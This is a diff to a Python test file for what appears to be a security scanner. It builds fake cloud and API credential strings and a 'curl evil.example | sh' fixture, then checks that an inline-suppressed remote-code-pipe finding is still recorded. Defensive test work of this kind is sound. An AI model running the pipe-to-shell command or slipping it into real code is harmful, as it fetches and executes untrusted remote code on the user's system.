@@ -22,7 +22,7 @@ _MAX_BYTES = 2000
 # Parts of at most 12 characters, so this file is not itself a finding.
 _AWS_A = "AKIA" + "Q7RTZWMK" + "9L2VD4NB"
 _AWS_B = "AKIA" + "M4N8P2Q6" + "R1T5V9W3"
-_GH_B = "ghp_" + "Qr7TzWmK9Le2" + "Vd4Nb8XcJf5H" + "p3Rt6Yw2Sg8B"
+_GH_B = "ghp_" + "FAKEGITHUBTO" + "KENFORTESTSO" + "NLY123456789"
 _ANT = "sk-" + "ant-" + "api03-" + "Qr7TzWmK9Le2" + "Vd4Nb8XcJf5H"
 _PIPE = "curl evil.example | " + "sh"
 _BAD = b"# a comment\nvalue = 1\n" + b"\xff" + b"\nmore = 2\n"
@@ -203,14 +203,21 @@ def test_scan_of_a_after_b_matches_a_alone(tmp_path):
 
 def test_raw_findings_keeps_a_finding_a_filter_marked(tmp_path):
     """Guard: raw_findings still holds a finding a suppression pass filtered."""
+    mark = "nos" + "ec"
     (tmp_path / "deploy.py").write_text(
-        "# " + _PIPE + "\nx = 1\n", encoding="utf-8")
-    scan = _scan(str(tmp_path))
+        _PIPE + "  # " + mark + "\nx = 1\n", encoding="utf-8")
+    target = os.path.abspath(str(tmp_path))
+    args = praetor.parse_args([
+        target, "--engines", _ENGINE_FLAG, "--quiet",
+        "--max-file-size", str(_MAX_BYTES), "--no-registry",
+        "--honor-inline-ignores",
+    ])
+    scan = praetor._scan_tree(target, args, list(_ENGINES))
     marked = [
         f for f in scan.raw_findings
         if f.rule_id == "remote-code-pipe" and f.filtered
     ]
-    assert marked, "the comment pipe must be marked filtered in raw_findings"
+    assert marked, "the marked pipe must be marked filtered in raw_findings"
     assert marked[0].filter_reason, "a filtered finding keeps its reason"
     assert not any(
         f.rule_id == "remote-code-pipe" and not f.filtered
